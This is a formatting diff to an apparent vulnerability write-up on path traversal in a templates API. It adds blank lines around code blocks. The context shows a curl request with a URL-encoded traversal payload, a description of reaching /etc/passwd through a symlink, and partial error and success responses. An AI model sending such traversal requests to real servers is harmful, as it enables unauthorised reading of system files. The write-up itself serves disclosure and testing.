@@ -27,6 +27,7 @@ GET /api/v4/templates/gitignores/<name>
 ```
 
 Test URL-encoded traversal:
+
 ```bash
 curl "https://target.example.com/api/v4/templates/gitignores/%2e%2e%2fsome-file%2ea"
 ```
@@ -78,6 +79,7 @@ Server resolves path to symlink → follows to `/etc/passwd` → returns content
 ## Example Requests and Responses
 
 **Error response (leaks temp path):**
+
 ```http
 HTTP/1.1 422 Unprocessable Entity
 {
@@ -86,6 +88,7 @@ HTTP/1.1 422 Unprocessable Entity
 ```
 
 **Successful traversal read:**
+
 ```http
 HTTP/1.1 200 OK
 {
